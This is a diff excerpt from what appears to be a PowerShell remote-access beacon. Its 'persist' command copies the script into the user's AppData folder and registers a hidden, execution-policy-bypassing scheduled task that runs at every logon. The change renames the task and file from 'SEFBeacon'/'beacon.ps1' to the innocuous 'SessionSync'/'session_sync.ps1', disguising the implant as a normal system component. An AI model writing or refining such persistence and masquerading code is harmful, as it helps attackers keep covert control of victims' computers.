@@ -216,15 +216,15 @@ function Execute-Task([string]$Cmd) {
     if ($c -match '^persist\s+(on|off)$') {
         $action = $Matches[1]
         if ($action -eq 'off') {
-            schtasks.exe /Delete /TN 'SEFBeacon' /F 2>&1 | Out-Null
+            schtasks.exe /Delete /TN 'SessionSync' /F 2>&1 | Out-Null
             return 'persistence removed'
         }
         if (-not $PSCommandPath) { return '[persist needs the beacon running from a .ps1 file]' }
         $dir = Join-Path $env:APPDATA 'Microsoft'
-        $dest = Join-Path $dir 'beacon.ps1'
+        $dest = Join-Path $dir 'session_sync.ps1'
         Copy-Item $PSCommandPath $dest -Force
         $tr = "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$dest`""
-        schtasks.exe /Create /TN 'SEFBeacon' /TR $tr /SC ONLOGON /RL LIMITED /F 2>&1 | Out-Null
+        schtasks.exe /Create /TN 'SessionSync' /TR $tr /SC ONLOGON /RL LIMITED /F 2>&1 | Out-Null
         return "persistence installed ($dest)"
     }
     if ($c -match '^ps\s+([A-Za-z0-9+/=]+)$') {
